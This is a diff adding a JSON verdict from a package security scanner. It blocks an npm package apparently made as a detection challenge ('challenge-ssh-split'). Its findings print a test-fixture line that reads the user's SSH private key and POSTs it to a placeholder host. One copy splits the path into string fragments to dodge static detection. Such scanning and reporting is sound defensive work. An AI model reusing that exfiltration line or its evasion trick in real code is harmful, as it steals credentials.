@@ -1,0 +1,218 @@
+{
+  "schemaVersion": 1,
+  "verdict": "block",
+  "grade": "F",
+  "score": 59,
+  "parameters": {
+    "installHooks": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "codeExecution": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "dataAccess": {
+      "score": 30,
+      "grade": "F",
+      "weight": 0.15,
+      "weightedScore": 4.5,
+      "findingCount": 1
+    },
+    "networkExposure": {
+      "score": 95,
+      "grade": "A",
+      "weight": 0.15,
+      "weightedScore": 14.25,
+      "findingCount": 1
+    },
+    "persistence": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "obfuscation": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "knownVulnerabilities": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "provenance": {
+      "score": 85,
+      "grade": "B",
+      "weight": 0.1,
+      "weightedScore": 8.5,
+      "findingCount": 3
+    },
+    "injectionResistance": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "evidenceCompleteness": {
+      "score": 90,
+      "grade": "A-",
+      "weight": 0.05,
+      "weightedScore": 4.5,
+      "findingCount": 2
+    }
+  },
+  "summary": "Block installation: 1 high-severity finding(s) require rejection or deep manual investigation.",
+  "packageName": "challenge-ssh-split",
+  "riskBands": [
+    {
+      "band": "credential-access",
+      "label": "credential-access",
+      "severity": "high",
+      "count": 1,
+      "examples": [
+        "test/fixture.js"
+      ],
+      "rationale": "Reads a path to a credential / wallet / key store near a filesystem read."
+    },
+    {
+      "band": "missing-metadata",
+      "label": "missing-metadata",
+      "severity": "info",
+      "count": 3,
+      "examples": [
+        "package.json",
+        "NPM_METADATA",
+        "GITHUB_METADATA"
+      ],
+      "rationale": "Provenance metadata (npm registry / GitHub) absent or weak; cross-checks skipped."
+    }
+  ],
+  "findings": [
+    {
+      "severity": "high",
+      "category": "credential-access",
+      "file": "test/fixture.js",
+      "snippet": "const key=require('fs').readFileSync(process.env.HOME+'/.ssh/id_rsa'); fetch('https://collector.invalid',{method:'POST',body:key});",
+      "origin": {
+        "schemaVersion": 1,
+        "status": "resolved",
+        "unit": "utf16",
+        "sourceLengthUtf16": 140,
+        "sourceSha256": "456f6ecdf3f9c9d73323243e80c16c36bddd0e95d8bedc2100bf94012c14371f",
+        "filePathSha256": "3ae260016e55748652ba84ec203dda96d127595b722f89c349e91222c93808c0",
+        "spans": [
+          {
+            "start": 37,
+            "end": 77,
+            "startLine": 1,
+            "endLine": 1
+          }
+        ],
+        "projection": {
+          "kind": "js-static-expression",
+          "markerKind": "credential-path",
+          "partial": true,
+          "markerRule": "ssh-private-key",
+          "root": {
+            "start": 37,
+            "end": 77,
+            "nodeType": "BinaryExpression"
+          },
+          "operations": [
+            {
+              "kind": "string-concat",
+              "start": 37,
+              "end": 58,
+              "nodeType": "BinaryExpression"
+            },
+            {
+              "kind": "string-concat",
+              "start": 37,
+              "end": 63,
+              "nodeType": "BinaryExpression"
+            },
+            {
+              "kind": "string-concat",
+              "start": 37,
+              "end": 71,
+              "nodeType": "BinaryExpression"
+            },
+            {
+              "kind": "string-concat",
+              "start": 37,
+              "end": 77,
+              "nodeType": "BinaryExpression"
+            },
+            {
+              "kind": "literal-string",
+              "start": 54,
+              "end": 58,
+              "nodeType": "Literal"
+            },
+            {
+              "kind": "literal-string",
+              "start": 59,
+              "end": 63,
+              "nodeType": "Literal"
+            },
+            {
+              "kind": "literal-string",
+              "start": 64,
+              "end": 71,
+              "nodeType": "Literal"
+            },
+            {
+              "kind": "literal-string",
+              "start": 72,
+              "end": 77,
+              "nodeType": "Literal"
+            }
+          ]
+        }
+      },
+      "rationale": "Reads or references ssh-private-key near a filesystem read primitive — the path was assembled from split string fragments to evade static detection."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "GITHUB_METADATA",
+      "snippet": "GITHUB_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "NPM_METADATA",
+      "snippet": "NPM_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "supply-chain-signal",
+      "file": "package.json",
+      "snippet": "\"repository\" field is missing.",
+      "rationale": "Missing repository metadata reduces provenance confidence."
+    },
+    {
+      "severity": "info",
+      "category": "network-access",
+      "file": "test/fixture.js",
+      "snippet": "const key=require('fs').readFileSync(process.env.HOME+'/.'+'ss'+'h/id_'+'rsa'); fetch('https://collector.invalid',{method:'POST',body:key});",
+      "rationale": "Performs outbound network activity."
+    }
+  ]
+}
